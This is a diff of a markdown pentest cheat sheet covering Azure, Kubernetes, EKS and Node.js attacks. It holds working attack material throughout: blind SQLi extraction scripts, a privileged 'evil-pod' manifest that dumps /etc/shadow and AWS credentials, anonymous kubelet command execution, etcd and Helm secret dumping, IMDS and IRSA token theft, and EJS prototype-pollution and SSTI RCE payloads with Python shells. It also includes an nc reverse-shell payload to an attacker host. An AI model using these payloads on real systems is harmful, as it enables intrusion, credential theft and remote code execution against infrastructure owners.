-> Custom roles with `tableServices/tables/entities/read` are easy to miss — always check role definitions with `az role definition list` when you find a group with a non-standard role name.
+```powershell
+$ctx = (Get-AzStorageAccount -ResourceGroupName <rg> -Name <account>).Context
+Get-AzStorageTable -Context $ctx
+# reading entities needs Microsoft.Azure.Cosmos.Table or REST API
+```
+
+> Custom roles with `tableServices/tables/entities/read` are easy to miss — always check the role definition with `az role definition list` when you see a non-standard role name.
 
 ---
 
 ## Azure Function App
 
-Serverless compute — code runs on HTTP trigger without managing infrastructure. Equivalent to AWS Lambda. The app has an API endpoint and commonly connects to a backend database. Same web vulnerabilities apply: SQLi, command injection, SSRF.
+Serverless compute — code runs on HTTP trigger. Equivalent to AWS Lambda.
 
 ### Enumeration via management API
 ```bash
-# Requires at least Reader on the resource group
-
-# PowerShell (from Kudu or Az module)
-$authHeader = @{ Authorization = "Bearer $token" }
-$sub = "<subscriptionId>"
-$rg = "<resourceGroup>"
-$fn = "<functionAppName>"
-
-# List all functions and their invoke URLs
-Invoke-RestMethod -Uri "https://management.azure.com/subscriptions/$sub/resourceGroups/$rg/providers/Microsoft.Web/sites/$fn/functions?api-version=2019-08-01" -Headers $authHeader | Select-Object -ExpandProperty value
-
-# Bash equivalent
 curl -s -H "Authorization: Bearer $TOKEN" \
   "https://management.azure.com/subscriptions/<sub>/resourceGroups/<rg>/providers/Microsoft.Web/sites/<fn>/functions?api-version=2019-08-01" \
   | python3 -m json.tool
 ```
 
-The response contains `invoke_url_template` — the callable HTTP endpoint. Structure is always:
-```
-https://<functionapp>.azurewebsites.net/api/<function_name>
-```
-
 ### SQL Injection — testing methodology
 
-Function Apps often accept JSON input and query a backend SQL database without parameterization:
-```sql
--- Vulnerable pattern
-SELECT * FROM subscribers WHERE Email = '$email';
-```
-
-**Step 1 — confirm the endpoint accepts input:**
 ```bash
-curl -s https://<fn>.azurewebsites.net/api/<trigger> \
-  -d '{"email": "test@example.com"}'
-```
+# Confirm the endpoint
+curl -s https://<fn>.azurewebsites.net/api/<trigger> -d '{"email": "test@example.com"}'
 
-**Step 2 — test for error-based SQLi** (single quote):
-```bash
-curl -s https://<fn>.azurewebsites.net/api/<trigger> \
-  -d '{"email": "'"'"'"}'
-# If error in response → error-based SQLi possible
-# If empty response → blind SQLi, continue with time-based
-```
+# Test for error-based SQLi
+curl -s https://<fn>.azurewebsites.net/api/<trigger> -d '{"email": "'"'"'"}'
 
-**Step 3 — confirm database type and time-based SQLi:**
-```bash
+# Time-based SQLi confirmation
 # MSSQL
 time curl -s https://<fn>.azurewebsites.net/api/<trigger> \
   -d '{"email": "'"'"' WAITFOR DELAY '"'"'0:0:05'"'"'--"}'
 
 # MySQL
-time curl -s https://<fn>.azurewebsites.net/api/<trigger> \
-  -d '{"email": "'"'"' sleep(5)--"}'
+time curl -s https://<fn>.azurewebsites.net/api/<trigger> -d '{"email": "'"'"' sleep(5)--"}'
 
 # PostgreSQL
-time curl -s https://<fn>.azurewebsites.net/api/<trigger> \
-  -d '{"email": "'"'"'; SELECT pg_sleep(5)--"}'
+time curl -s https://<fn>.azurewebsites.net/api/<trigger> -d '{"email": "'"'"'; SELECT pg_sleep(5)--"}'
 ```
-> If response takes ~5 seconds → time-based blind SQLi confirmed.
 
 ### Time-based blind SQLi — data exfiltration (MSSQL)
 
-Exfiltrate character by character using `WAITFOR DELAY`. If condition is TRUE → server delays → we read the result.
-
-**Find table name length:**
 ```bash
 #!/bin/bash
 URL="https://<fn>.azurewebsites.net/api/<trigger>"
-curl -s -X POST "$URL" --data '{"email": "warmup"}' > /dev/null  # warmup to avoid false positive on first request
+curl -s -X POST "$URL" --data '{"email": "warmup"}' > /dev/null
 
+# Find table name length
 for ((i = 1; i <= 50; i++)); do
     SECONDS=0
     curl -s -X POST "$URL" --data @<(cat <<EOF
@@ -1300,20 +1924,18 @@ EOF
         echo "Table name length: $i"
         break
     fi
-    echo "Length $i - no match (${SECONDS}s)"
 done
 ```
 
-**Extract table name character by character:**
 ```bash
 #!/bin/bash
 URL="https://<fn>.azurewebsites.net/api/<trigger>"
-TABLE_LEN=<n>  # from previous script
+TABLE_LEN=<n>
 curl -s -X POST "$URL" --data '{"email": "warmup"}' > /dev/null
 
 found_chars=""
 for ((i = 1; i <= TABLE_LEN; i++)); do
-    for j in $(seq 97 122) $(seq 48 57) 95; do  # a-z, 0-9, underscore
+    for j in $(seq 97 122) $(seq 48 57) 95; do
         SECONDS=0
         curl -s -X POST "$URL" --data @<(cat <<EOF
 {"email": "'IF ASCII(LOWER(SUBSTRING((SELECT TOP 1 NAME FROM sysobjects WHERE xtype='U'),$i,1)))=$j WAITFOR DELAY '00:00:08'--"}
@@ -1330,18 +1952,7 @@ done
 echo "Table Name: $found_chars"
 ```
 
-> Use WAITFOR delay of 8 seconds and threshold of 7 to absorb network jitter. The first request warmup prevents false positives from TCP connection setup latency. `sysobjects WHERE xtype='U'` selects only user-defined tables, not system tables. `TOP 1` gets the first table — increment with `OFFSET` to get subsequent ones.
-
-### Attack chain summary
-```
-Compromised low-priv account
-  → App Service with Managed Identity (visible in Kudu env vars)
-  → Token request from IDENTITY_ENDPOINT
-  → management API: list resources in resource group
-  → discover Function App name and invoke URL
-  → HTTP trigger accepts user input → SQL injection
-  → blind time-based exfiltration → database contents
-```
+> WAITFOR delay 8s + threshold 7s — absorbs network jitter. First warmup request prevents TCP setup latency false positives.
 
 ---
 
@@ -1356,12 +1967,10 @@ export APISERVER=https://kubernetes.default.svc
 export NS=$(cat /var/run/secrets/kubernetes.io/serviceaccount/namespace)
 ```
 
-> These files are automatically mounted in every pod. `APISERVER` is always reachable at this address from inside the cluster.
+> These files are automatically mounted in every pod.
 
 ### Who am I?
-
 ```bash
-# Decode JWT token — check "sub" field: system:serviceaccount:<namespace>:<name>
 echo $TOKEN | cut -d. -f2 | base64 -d 2>/dev/null | python3 -m json.tool | grep sub
 ```
 
@@ -1370,28 +1979,24 @@ echo $TOKEN | cut -d. -f2 | base64 -d 2>/dev/null | python3 -m json.tool | grep 
 ## Kubernetes — Enumeration
 
 ### List namespaces
-
 ```bash
 curl -s --cacert $CACERT -H "Authorization: Bearer $TOKEN" \
   $APISERVER/api/v1/namespaces | python3 -m json.tool | grep '"name"'
 ```
 
 ### List pods
-
 ```bash
 curl -s --cacert $CACERT -H "Authorization: Bearer $TOKEN" \
   $APISERVER/api/v1/namespaces/<namespace>/pods | python3 -m json.tool
 ```
 
 ### List secrets
-
 ```bash
 curl -s --cacert $CACERT -H "Authorization: Bearer $TOKEN" \
   $APISERVER/api/v1/namespaces/<namespace>/secrets | python3 -m json.tool
 ```
 
 ### Read a specific secret
-
 ```bash
 curl -s --cacert $CACERT -H "Authorization: Bearer $TOKEN" \
   $APISERVER/api/v1/namespaces/<namespace>/secrets/<secret-name> \
@@ -1404,7 +2009,6 @@ curl -s --cacert $CACERT -H "Authorization: Bearer $TOKEN" \
 ## Kubernetes — RBAC Enumeration
 
 ### What can I do in a namespace?
-
 ```bash
 curl -s --cacert $CACERT \
   -H "Authorization: Bearer $TOKEN" \
@@ -1415,7 +2019,6 @@ curl -s --cacert $CACERT \
 ```
 
 ### Check permissions across all namespaces
-
 ```bash
 for ns in default kube-system monitoring staging production; do
   echo "=== $ns ==="
@@ -1428,103 +2031,203 @@ for ns in default kube-system monitoring staging production; do
 done
 ```
 
-> Cross-namespace RBAC misconfiguration: a service account in namespace A has a RoleBinding in namespace B. Always check permissions in every namespace, not just the current one.
-
-### Check a specific action
-
-```bash
-curl -s --cacert $CACERT \
-  -H "Authorization: Bearer $TOKEN" \
-  -H "Content-Type: application/json" \
-  -X POST $APISERVER/apis/authorization.k8s.io/v1/selfsubjectaccessreviews \
-  -d '{"apiVersion":"authorization.k8s.io/v1","kind":"SelfSubjectAccessReview","spec":{"resourceAttributes":{"namespace":"kube-system","verb":"list","resource":"secrets"}}}' \
-  | python3 -m json.tool
-# "allowed": true = you have access
-```
-
 ### bind verb — privilege escalation via RoleBinding
-
-`bind` on a Role/ClusterRole = can attach that role to any subject (SA/user/group).
-
 ```bash
-# Check if you have bind
 kubectl auth can-i bind role/backup-operator -n backup
 
-# Escalate — attach the role to your own SA
 kubectl create rolebinding pwn \
-  --role=backup-operator \               # --role for namespace Role
-  --clusterrole=<name> \                 # --clusterrole for ClusterRole
+  --role=backup-operator \
   --serviceaccount=<namespace>:<sa> \
   -n <target-namespace>
 
-# Verify new permissions
 kubectl auth can-i --list -n <target-namespace>
 ```
-
-> `--role` vs `--clusterrole` — use `--role` when binding a namespace-scoped Role, `--clusterrole` for cluster-wide ClusterRole. The error "not found" usually means you used the wrong flag.
-> If binding already exists — the escalation was already done in a previous attempt. Skip creation and check permissions directly.
 
 ---
 
 ## Kubernetes — CronJobs
 
-Scheduled tasks. Backup CronJobs often contain S3 bucket names and credentials in `command`, `args`, or `env`.
-
 ```bash
-# List CronJobs in a namespace (kubectl)
-kubectl get cronjobs -n <namespace>
-kubectl describe cronjob <name> -n <namespace>
-
-# List CronJobs in a namespace (curl)
 curl -s --cacert $CACERT -H "Authorization: Bearer $TOKEN" \
-  $APISERVER/apis/batch/v1/namespaces/<namespace>/cronjobs \
-  | python3 -m json.tool
+  $APISERVER/apis/batch/v1/namespaces/<namespace>/cronjobs | python3 -m json.tool
 
-# List CronJobs across all namespaces (requires ClusterRole)
-curl -s --cacert $CACERT -H "Authorization: Bearer $TOKEN" \
-  $APISERVER/apis/batch/v1/cronjobs \
-  | python3 -m json.tool
-
-# Read CronJob spec — look for S3 buckets, AWS keys, commands
 curl -s --cacert $CACERT -H "Authorization: Bearer $TOKEN" \
   $APISERVER/apis/batch/v1/namespaces/<namespace>/cronjobs/<name> \
   | python3 -m json.tool | grep -A5 -E "command|args|env|value|S3|bucket|AWS"
 ```
 
-> If a CronJob has no `AWS_ACCESS_KEY_ID` / `AWS_SECRET_ACCESS_KEY` in env and no IRSA annotation — it uses the **Node IAM Role via IMDS**. Hit `169.254.169.254` from your pod to get the same credentials the CronJob pod uses.
-> Always check: S3 bucket name in args/env, DATABASE_URL in env, secretKeyRef references (→ `kubectl get secret`).
+> If a CronJob has no `AWS_ACCESS_KEY_ID` in env and no IRSA annotation — it's using the Node IAM Role via IMDS.
+
+---
+
+## Privileged Pod Escape
+
+Pod with `privileged: true` or `hostPID: true` = you're basically on the node already. `nsenter -t 1` is the fastest path out.
 
 ```bash
+# check if pod is privileged
+cat /proc/1/status | grep -i cap
+# CapEff: 0000003fffffffff = full capabilities = privileged
 
-# List completed Jobs
-curl -s --cacert $CACERT -H "Authorization: Bearer $TOKEN" \
-  $APISERVER/apis/batch/v1/namespaces/<namespace>/jobs \
-  | python3 -m json.tool
+# Method 1: mount host filesystem
+mkdir /mnt/host
+mount /dev/sda1 /mnt/host  # or /dev/xvda1, /dev/nvme0n1p1
+chroot /mnt/host bash
+# now you're in the host filesystem
+
+# Method 2: nsenter (if hostPID or privileged)
+nsenter -t 1 -m -u -i -n -p -- bash
+# -t 1 = PID 1 (host init process)
+
+# Method 3: via /proc if hostPID
+ls /proc/1/root  # if accessible — you're on the host
+
+# find credentials on the host after escape
+cat /root/.aws/credentials
+cat /var/lib/kubelet/config.yaml
+find /etc/kubernetes -name "*.conf" -o -name "*.yaml" | xargs grep -l "token\|password" 2>/dev/null
 ```
+
+> `nsenter -t 1` = join the namespace of PID 1 (host init/systemd). Full access to the host.
+
+### Launch privileged pod (if you have permission to create pods)
+```yaml
+# evil-pod.yaml
+apiVersion: v1
+kind: Pod
+metadata:
+  name: evil-pod
+  namespace: default
+spec:
+  hostPID: true
+  hostNetwork: true
+  containers:
+  - name: evil
+    image: ubuntu
+    command: ["/bin/bash", "-c", "nsenter -t 1 -m -u -i -n -p -- bash -c 'cat /etc/shadow && cat /root/.aws/credentials'"]
+    securityContext:
+      privileged: true
+    volumeMounts:
+    - mountPath: /host
+      name: host-vol
+  volumes:
+  - name: host-vol
+    hostPath:
+      path: /
+```
+
+```bash
+kubectl apply -f evil-pod.yaml
+kubectl logs evil-pod
+kubectl delete pod evil-pod
+```
+
+---
+
+## Kubelet API (port 10250)
+
+Every node runs a kubelet API on 10250. If anonymous auth is on (and it still happens), you get unauthenticated RCE in any container on that node — no kubeconfig needed.
+
+```bash
+# check if kubelet API is accessible (from another pod via internal IP)
+NODE_IP=<node-internal-ip>
+
+# List pods on node (anonymous)
+curl -sk https://$NODE_IP:10250/pods | python3 -m json.tool | grep -E "name|namespace"
+
+# Execute command in any container on the node
+curl -sk -X POST "https://$NODE_IP:10250/run/<namespace>/<pod-name>/<container-name>" \
+  -d "cmd=id"
+
+curl -sk -X POST "https://$NODE_IP:10250/run/<namespace>/<pod-name>/<container-name>" \
+  -d "cmd=cat /var/run/secrets/kubernetes.io/serviceaccount/token"
+
+# with kubeletctl (if installed)
+kubeletctl pods --server $NODE_IP
+kubeletctl exec "id" --namespace <ns> --pod <pod> --container <container> --server $NODE_IP
+```
+
+> Anonymous kubelet access is a classic misconfiguration. If it's open — you can exec into any container on that node, including kube-system pods.
+
+---
+
+## hostPID / hostNetwork Abuse
+
+```bash
+# hostPID = you see all host processes
+ps aux  # run after exec into a pod with hostPID
+
+# find credentials in process args
+ps aux | grep -E "password|secret|key|token"
+
+# read env of another process (if privileged)
+cat /proc/<pid>/environ | tr '\0' '\n' | grep -iE "key|secret|token|pass"
+
+# hostNetwork = pod shares the host network stack
+# can reach internal services directly
+curl http://169.254.169.254/latest/meta-data/iam/security-credentials/  # AWS IMDS
+```
+
+---
+
+## etcd — Direct Access
+
+etcd is the only database of the entire cluster. Direct access bypasses RBAC entirely.
+
+> Available on self-managed / kubeadm clusters. In EKS — etcd is managed by AWS, not reachable from worker nodes.
+
+```bash
+etcdctl \
+  --endpoints=https://127.0.0.1:2379 \
+  --cacert=/etc/kubernetes/pki/etcd/ca.crt \
+  --cert=/etc/kubernetes/pki/etcd/server.crt \
+  --key=/etc/kubernetes/pki/etcd/server.key \
+  get / --prefix --keys-only
+
+etcdctl \
+  --endpoints=https://127.0.0.1:2379 \
+  --cacert=/etc/kubernetes/pki/etcd/ca.crt \
+  --cert=/etc/kubernetes/pki/etcd/server.crt \
+  --key=/etc/kubernetes/pki/etcd/server.key \
+  get /registry/secrets/ --prefix | strings | grep -iE "password|key|token|secret"
+```
+
+**Key paths:** `/registry/secrets/<ns>/<name>` · `/registry/pods/<ns>/<name>` · `/registry/clusterroles/<name>`
+
+---
+
+## Helm — Secret Extraction
+
+Helm stores release state as K8s Secrets — base64-encoded, not encrypted. If you can `get secrets`, you can read every Helm release including all the values passed at deploy time (passwords, connection strings, everything).
+
+```bash
+# find Helm secrets
+kubectl get secrets -A | grep helm.sh
+
+# decode release secret
+kubectl get secret <helm-release-secret> -n <namespace> -o jsonpath='{.data.release}' \
+  | base64 -d | base64 -d | gzip -d 2>/dev/null | python3 -m json.tool
+
+# or via helm cli if installed
+helm list -A
+helm get values <release> -n <namespace>
+helm get all <release> -n <namespace>
+```
+
+> Helm values usually have: DB passwords, API keys, connection strings, certificate data — everything passed at deploy time.
 
 ---
 
 ## EKS — IMDS from Inside a Pod
 
-If IMDSv1 is enabled or hop limit > 1, pod traffic reaches the Node's IMDS and returns the Node IAM role credentials.
-
 ```bash
-# Get the IAM role name attached to the Node
 curl -s http://169.254.169.254/latest/meta-data/iam/security-credentials/
-
-# Get temporary credentials for that role
 curl -s http://169.254.169.254/latest/meta-data/iam/security-credentials/<role-name>
-# Returns: AccessKeyId, SecretAccessKey, Token, Expiration
-```
 
-```bash
-# Export on attacker machine and use as AWS credentials
 export AWS_ACCESS_KEY_ID=<AccessKeyId>
 export AWS_SECRET_ACCESS_KEY=<SecretAccessKey>
 export AWS_SESSION_TOKEN=<Token>
-
 aws sts get-caller-identity
-# Returns: assumed-role/<node-role-name>/<instance-id>
 ```
 
 > Credentials expire (~1h). Re-run the curl from inside the pod to get fresh ones.
@@ -1533,13 +2236,10 @@ aws sts get-caller-identity
 
 ## EKS — SSM Session on EC2 Node
 
-No SSH needed. Requires `ssm:StartSession` permission on the IAM credentials.
-
 ```bash
 # Get Instance ID from Kubernetes node info
 curl -s --cacert $CACERT -H "Authorization: Bearer $TOKEN" \
   $APISERVER/api/v1/nodes | python3 -m json.tool | grep "providerID"
-# providerID: aws:///us-west-2a/i-0abc123def456 ← instance ID
 
 # Or via AWS CLI
 aws ec2 describe-instances --region <region> \
@@ -1550,202 +2250,147 @@ aws ec2 describe-instances --region <region> \
 aws ssm start-session --target <instance-id> --region <region> --profile <profile>
 ```
 
-> SSM requires no open ports and leaves no traces in auth.log.
-
-### SSM Plugin — install on Kali
-
 ```bash
+# Install SSM plugin on Kali
 curl "https://s3.amazonaws.com/session-manager-downloads/plugin/latest/ubuntu_64bit/session-manager-plugin.deb" -o /tmp/ssm-plugin.deb
 sudo dpkg -i /tmp/ssm-plugin.deb
 ```
 
-> Error `SessionManagerPlugin is not found` = plugin not installed.
-> Error `TargetNotConnected` = wrong region or SSM agent not running on instance.
+> SSM requires no open ports and leaves no traces in auth.log.
 
 ---
 
 ## EKS — containerd: Exec into Any Container on the Node
 
-After SSM shell on the Node, use `ctr` to exec into any running container including databases.
-
 ```bash
-# List all containers
 sudo ctr -n k8s.io containers list
-
-# List running tasks (containers with active processes)
 sudo ctr -n k8s.io tasks list
-
-# Find database container by name
 sudo ctr -n k8s.io containers list | grep -i "postgres\|mysql\|mongo\|db"
-
-# Exec into container — basic
 sudo ctr -n k8s.io tasks exec --exec-id pwn <container-id> sh
-
-# Better shell with TTY
 sudo ctr -n k8s.io tasks exec --tty --exec-id shell <container-id> /bin/bash
 ```
 
-> `-n k8s.io` is the containerd namespace for Kubernetes (not a K8s namespace). `--exec-id` is an arbitrary string — use anything.
-> `--tty` gives a proper interactive terminal. Without it arrow keys and tab completion don't work.
-> After exec — run `env` first. Container env vars almost always contain DB credentials, AWS keys, or API tokens.
+> `-n k8s.io` is the containerd namespace for Kubernetes. After exec — run `env` first.
+
+---
+
+## EKS — IRSA via kubectl exec into another pod
+
+### 1. Find pods with IRSA
+```bash
+kubectl exec <pod> -n <namespace> -- env | grep -E "AWS_ROLE_ARN|AWS_WEB_IDENTITY_TOKEN_FILE"
+```
+
+### 2. Read the token
+```bash
+kubectl exec <pod> -n <namespace> -- cat /var/run/secrets/eks.amazonaws.com/serviceaccount/token
+```
+
+### 3. Assume the role from attacker machine
+```bash
+aws sts assume-role-with-web-identity \
+  --role-arn <AWS_ROLE_ARN> \
+  --role-session-name pentest \
+  --web-identity-token <token> \
+  --region <region>
+
+export AWS_ACCESS_KEY_ID=<AccessKeyId>
+export AWS_SECRET_ACCESS_KEY=<SecretAccessKey>
+export AWS_SESSION_TOKEN=<SessionToken>
+
+aws sts get-caller-identity
+```
+
+---
+
+## EKS — RBAC Cross-Namespace Enumeration (kubectl)
+
+```bash
+kubectl auth can-i --list
+kubectl auth can-i --list -n <namespace>
+
+# High-value permissions
+# pods/exec   → exec into any pod in that namespace
+# secrets     → read all secrets
+# pods/log    → read pod logs (may contain creds)
+```
+
+> Always check ALL custom namespaces — default/kube-system are not the only places.
+
+---
+
+## kubectl — Pentest Playbook
+
+```bash
+# Who am I
+cat /var/run/secrets/kubernetes.io/serviceaccount/token | cut -d. -f2 | base64 -d 2>/dev/null | python3 -m json.tool | grep sub
+
+# Permissions
+kubectl auth can-i --list
+kubectl auth can-i --list -n <namespace>
+kubectl auth can-i get secrets -n kube-system
+kubectl auth can-i exec pods -n analytics
+
+# Namespace & resource discovery
+kubectl get namespaces
+kubectl get pods -A
+kubectl get secrets -n <namespace>
+kubectl get serviceaccounts -n <namespace>
+kubectl get deployments -n <namespace>
+kubectl get cronjobs -n <namespace>
+kubectl describe pod <pod-name> -n <namespace>
+
+# Exec
+kubectl exec -it <pod> -n <namespace> -- sh
+kubectl exec <pod> -n <namespace> -- env
+kubectl exec <pod> -n <namespace> -- cat /var/run/secrets/eks.amazonaws.com/serviceaccount/token
+
+# Read secrets
+kubectl get secret <name> -n <namespace> -o json
+kubectl get secret <name> -n <namespace> -o jsonpath='{.data.<key>}' | base64 -d
+
+# Logs
+kubectl logs <pod> -n <namespace>
+kubectl logs <pod> -n <namespace> --previous
+```
 
 ---
 
 ## PostgreSQL — Connect via Unix Socket
 
-Inside a database container, the Unix socket connection bypasses network auth. If `pg_hba.conf` has `local all postgres trust` — no password needed.
+Inside a database container, the Unix socket connection bypasses network auth.
 
 ```bash
 psql -U postgres
-# or
 psql -U postgres -h /var/run/postgresql
 ```
 
 ```sql
-\l                          -- list databases
-\c <database>               -- connect to database
-\dt                         -- list tables
-\d <table>                  -- describe table schema
+\l
+\c <database>
+\dt
 SELECT * FROM users LIMIT 10;
 SELECT * FROM aws_credentials;
-\q                          -- quit
+\q
 ```
 
 ---
 
-## Prototype Pollution (Node.js)
-
-### How to identify a vulnerable merge function
-
-```javascript
-// Vulnerable pattern — iterates user-supplied keys without filtering __proto__
-function deepMerge(target, source) {
-  for (const key of Object.keys(source)) {
-    if (typeof source[key] === 'object') {
-      deepMerge(target[key], source[key])  // deepMerge(Object.prototype, payload)
-    } else {
-      target[key] = sourceVal              // Object.prototype[key] = value
-    }
-  }
-}
-// Fix would be: if (key === '__proto__' || key === 'constructor') continue;
-```
-
-> `JSON.parse` treats `__proto__` as a regular own key. `Object.keys()` returns it. The merge writes into `Object.prototype` — affecting every object in the Node.js process.
-
-### Confirm pollution is working
-
-```bash
-# Send test payload
-curl -s -X PATCH /api/<endpoint> \
-  -H "Content-Type: application/json" \
-  -d '{"__proto__": {"testpwned": "yes"}}'
-
-# If a subsequent response contains testpwned anywhere — pollution works
-# Alternative key if __proto__ is filtered:
-# {"constructor": {"prototype": {"testpwned": "yes"}}}
-```
-
-### EJS RCE via polluted outputFunctionName
-
-EJS inserts `outputFunctionName` directly into generated JS code without sanitization. Polluting it via `Object.prototype` causes RCE on the next template render.
-
-```json
-{
-  "__proto__": {
-    "outputFunctionName": "x;require('child_process').execSync('id 1>&2; exit 1')//",
-    "cache": false
-  }
-}
-```
-
-> Step 1: send pollution via PATCH to the merge endpoint.
-> Step 2: trigger EJS render via GET on any page that renders a template.
-> `cache: false` — critical. EJS caches compiled templates by filename. Without this, the first polluted command is baked into the cache and subsequent PATCH requests have no effect.
-> `1>&2; exit 1` — redirect stdout to stderr so execSync throws and output appears in the HTTP 500 error body.
-
-### EJS RCE — Python interactive shell (blind error reflection)
-
-```python
-import requests, base64, re
-from html import unescape
-
-def execute(cmd, base_url, patch_url, trigger_url, cookie):
-    cmd_b64 = base64.b64encode(f"{cmd} 1>&2; exit 1".encode()).decode()
-    js = f"x;process.mainModule.require('child_process').execSync(Buffer.from('{cmd_b64}','base64').toString())//"
-    payload = {**base_patch_payload, "__proto__": {"outputFunctionName": js, "cache": False}}
-    headers = {"Cookie": cookie}
-    requests.patch(patch_url, json=payload, headers=headers)
-    resp = requests.get(trigger_url, headers=headers)
-    html = re.sub(r'<br\s*/?>', '\n', resp.text)
-    text = unescape(re.sub(r'<[^>]+>', '', html)).replace('\xa0', ' ')
-    m = re.search(r'Command failed:.+?\n(.*?)\n\s+at\s', text, re.DOTALL)
-    return m.group(1).strip() if m else "[no output]"
-```
-
-> base64-encode the command to avoid quote escaping issues in the JS payload.
-> Output is extracted from between `Command failed: <cmd>\n` and the Node.js stack trace.
-
-### Read files via error reflection (blind RCE without reverse shell)
-
-`execSync` throws on command failure and Node.js reflects the error message in the HTTP response. Use this to read files without an outbound connection.
-
-```json
-{"__proto__": {"outputFunctionName": "x;require('child_process').execSync('cat /var/run/secrets/kubernetes.io/serviceaccount/token 1>&2; exit 1')//", "cache": false}}
-{"__proto__": {"outputFunctionName": "x;require('child_process').execSync('cat /etc/passwd 1>&2; exit 1')//", "cache": false}}
-{"__proto__": {"outputFunctionName": "x;require('child_process').execSync('env 1>&2; exit 1')//", "cache": false}}
-```
-
-### Reverse shell — use exec not execSync
-
-`execSync` blocks the Node.js event loop — the server hangs and becomes unreachable. Use async `exec` for long-running processes.
-
-```json
-{"__proto__": {"outputFunctionName": "x;require('child_process').exec('rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|sh -i 2>&1|nc <IP> <PORT> >/tmp/f').toString()//"}}
-```
-
-```bash
-# Listener on attacker machine
-nc -lvnp <PORT>
-```
-
-> `/dev/tcp` only works in bash. Alpine/busybox containers have `sh` which doesn't support it — use mkfifo+nc instead.
-
----
+# Web / Node.js Attacks
 
 ## IDOR — Insecure Direct Object Reference
 
-Server returns data/performs action based on user-supplied ID without verifying ownership.
-
-### Detect
-Look for IDs in URL params, POST body, JSON, cookies:
-```
-GET /api/users/1337/profile
-GET /api/orders/9821
-POST /api/reset-password  {"userId": 1}
-```
-
-### Exploit
-Enumerate IDs — try other users' IDs, admin IDs (0, 1, admin):
 ```bash
-# Brute-force IDs with ffuf
 ffuf -u "http://<target>/api/users/FUZZ" -w /usr/share/wordlists/seclists/Fuzzing/4-digits-0009.txt
-
-# Or manually — change userId/orderId/reportId in Burp Repeater
 ```
+
 > Common targets: password reset, profile data, file download, order history, admin functions.
-> Always check both GET (read) and POST/PUT/DELETE (write/delete other users' data).
 
 ---
 
 ## SSTI / SSJI — Node.js Template Injection → RCE
 
-**SSTI** = user input passed to a template engine (Handlebars, Pug, EJS, Nunjucks) without sanitization.
-**SSJI** = same result via direct `eval()` or `Function()`.
-
-In Node.js both lead to the same outcome — JavaScript execution in the server process with access to `global`, `process`, `require`.
-
-### Attack chain
+**Attack chain:**
 ```
 IDOR → admin access → admin panel feature (report gen, preview, export) → SSTI → RCE
 ```
@@ -1757,24 +2402,13 @@ IDOR → admin access → admin panel feature (report gen, preview, export) → 
 ${7*7}           → EJS / template literals
 <%= 7*7 %>       → EJS
 ```
-> `49` in response = template evaluated your input. Generic error = possibly still vulnerable but throws.
 
-### RCE payload (Node.js template engines)
+### RCE payload (Node.js)
 ```
 global.process.mainModule.require("child_process").execSync("id").toString()
 ```
-> Works in Handlebars, Pug, EJS, Nunjucks — any engine that evaluates JS expressions in the Node.js global scope.
-
-### POST parameter injection
-```bash
-curl -s -X POST http://<target>/admin/reports \
-  -d 'template=global.process.mainModule.require("child_process").execSync("id").toString()'
-```
 
 ### Python pseudo-shell for SSJI endpoint
-
-Wrap commands in base64 to avoid quote escaping issues in the JS payload:
-
 ```python
 #!/usr/bin/env python3
 import requests, base64
@@ -1799,178 +2433,60 @@ while True:
     if cmd: print(execute(cmd))
 ```
 
-> `2>&1 || true` — forces exit 0 so `execSync` doesn't throw and app returns output instead of generic error.
-> App shows "Report generation error" when execSync throws (non-zero exit) — always append `|| true`.
-
 ---
 
-## EKS — IRSA via kubectl exec into another pod
+## Prototype Pollution (Node.js)
 
-When you have `pods/exec` in a namespace and pods there have IRSA configured — steal their token and assume the role from your attacker machine.
-
-### 1. Find pods with IRSA
+### Confirm pollution is working
 ```bash
-kubectl exec <pod> -n <namespace> -- env | grep -E "AWS_ROLE_ARN|AWS_WEB_IDENTITY_TOKEN_FILE"
-```
-> `AWS_ROLE_ARN` + `AWS_WEB_IDENTITY_TOKEN_FILE` present = IRSA configured.
+curl -s -X PATCH /api/<endpoint> \
+  -H "Content-Type: application/json" \
+  -d '{"__proto__": {"testpwned": "yes"}}'
 
-### 2. Read the token
-```bash
-kubectl exec <pod> -n <namespace> -- cat /var/run/secrets/eks.amazonaws.com/serviceaccount/token
+# Alternative if __proto__ is filtered:
+# {"constructor": {"prototype": {"testpwned": "yes"}}}
 ```
 
-### 3. Assume the role from attacker machine
-```bash
-aws sts assume-role-with-web-identity \
-  --role-arn <AWS_ROLE_ARN> \
-  --role-session-name pentest \
-  --web-identity-token <token> \
-  --region <region>
-
-export AWS_ACCESS_KEY_ID=<AccessKeyId>
-export AWS_SECRET_ACCESS_KEY=<SecretAccessKey>
-export AWS_SESSION_TOKEN=<SessionToken>
-
-aws sts get-caller-identity
+### EJS RCE via polluted outputFunctionName
+```json
+{
+  "__proto__": {
+    "outputFunctionName": "x;require('child_process').execSync('id 1>&2; exit 1')//",
+    "cache": false
+  }
+}
 ```
 
-> Token is a JWT signed by EKS OIDC. AWS STS trusts it because the role's Trust Policy allows `sts:AssumeRoleWithWebIdentity` from that OIDC provider + specific serviceaccount.
-> Token expires — re-read from pod if credentials stop working.
+### EJS RCE — Python interactive shell
+```python
+import requests, base64, re
+from html import unescape
 
----
-
-## IAM Role Chaining
-
-When a role has `sts:AssumeRole` on another role — chain assumptions to escalate privileges.
-
-### Detect
-Read attached policies on current role → look for `sts:AssumeRole` action:
-```bash
-aws iam list-attached-role-policies --role-name <role> --profile <profile>
-aws iam get-policy --policy-arn <arn> --profile <profile>
-aws iam get-policy-version --policy-arn <arn> --version-id <v> --profile <profile>
-# Look for: "Action": "sts:AssumeRole", "Resource": "arn:aws:iam::<account>:role/<target>"
+def execute(cmd, patch_url, trigger_url, cookie):
+    cmd_b64 = base64.b64encode(f"{cmd} 1>&2; exit 1".encode()).decode()
+    js = f"x;process.mainModule.require('child_process').execSync(Buffer.from('{cmd_b64}','base64').toString())//"
+    payload = {"__proto__": {"outputFunctionName": js, "cache": False}}
+    headers = {"Cookie": cookie}
+    requests.patch(patch_url, json=payload, headers=headers)
+    resp = requests.get(trigger_url, headers=headers)
+    html = re.sub(r'<br\s*/?>', '\n', resp.text)
+    text = unescape(re.sub(r'<[^>]+>', '', html)).replace('\xa0', ' ')
+    m = re.search(r'Command failed:.+?\n(.*?)\n\s+at\s', text, re.DOTALL)
+    return m.group(1).strip() if m else "[no output]"
 ```
 
-### Assume the next role
-```bash
-aws sts assume-role \
-  --role-arn <target-role-arn> \
-  --role-session-name pentest \
-  --profile <current-profile>
-
-# Export creds and verify
-export AWS_ACCESS_KEY_ID=<key>
